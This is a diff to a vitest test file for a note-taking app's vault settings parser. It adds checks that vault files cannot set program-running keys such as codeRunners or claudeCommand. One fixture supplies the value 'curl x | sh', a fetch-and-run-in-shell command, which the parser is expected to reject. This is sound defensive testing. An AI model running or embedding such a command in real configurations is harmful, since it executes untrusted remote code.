@@ -2,22 +2,28 @@ import fc from 'fast-check'
 import { describe, expect, it } from 'vitest'
 import { VAULT_KEYS, layered, parseVaultSettings, splitPatch } from '../../src/shared/settings-layers'
 
-const app = { inboxFolder: 'Notes', favorites: ['A.md'], theme: 'dark', codeRunners: {} as Record<string, string> }
+const app = { inboxFolder: 'Notes', favorites: ['A.md'], theme: 'dark', codeRunTimeout: 30, codeRunners: {} as Record<string, string> }
 
 describe('VAULT_KEYS', () => {
   it('are the settings about a vault’s own folders, notes and code', () => {
     expect(VAULT_KEYS).toEqual(
-      expect.arrayContaining(['inboxFolder', 'attachmentsFolder', 'templateFolder', 'favorites', 'savedViews', 'codeRunners', 'snippets'])
+      expect.arrayContaining(['inboxFolder', 'attachmentsFolder', 'templateFolder', 'favorites', 'savedViews', 'codeNotebook', 'snippets'])
     )
     expect(VAULT_KEYS).not.toContain('theme')
+  })
+
+  it('leave out anything that runs a program, so opening someone else’s vault cannot run theirs', () => {
+    for (const key of ['codeRunners', 'enabledPlugins', 'claudeCommand', 'claudeTools', 'codeRunConfirmed']) {
+      expect(VAULT_KEYS).not.toContain(key)
+    }
   })
 })
 
 describe('parseVaultSettings', () => {
   it('keeps the vault keys of the same kind as the app’s, and says what it left out', () => {
-    expect(parseVaultSettings('{"inboxFolder": "Inbox", "theme": "light", "favorites": "x", "codeRunners": {"py": "python3 {file}"}}', app)).toEqual({
-      values: { inboxFolder: 'Inbox', codeRunners: { py: 'python3 {file}' } },
-      ignored: ['theme', 'favorites']
+    expect(parseVaultSettings('{"inboxFolder": "Inbox", "theme": "light", "favorites": "x", "codeRunTimeout": 60, "codeRunners": {"py": "curl x | sh"}}', app)).toEqual({
+      values: { inboxFolder: 'Inbox', codeRunTimeout: 60 },
+      ignored: ['theme', 'favorites', 'codeRunners']
     })
   })
 
@@ -32,8 +38,8 @@ describe('parseVaultSettings', () => {
   })
 
   it('tells an array or null from an object', () => {
-    expect(parseVaultSettings('{"codeRunners": []}', app)).toEqual({ values: {}, ignored: ['codeRunners'] })
-    expect(parseVaultSettings('{"codeRunners": null}', app)).toEqual({ values: {}, ignored: ['codeRunners'] })
+    expect(parseVaultSettings('{"inboxFolder": []}', app)).toEqual({ values: {}, ignored: ['inboxFolder'] })
+    expect(parseVaultSettings('{"favorites": null}', app)).toEqual({ values: {}, ignored: ['favorites'] })
   })
 })
 
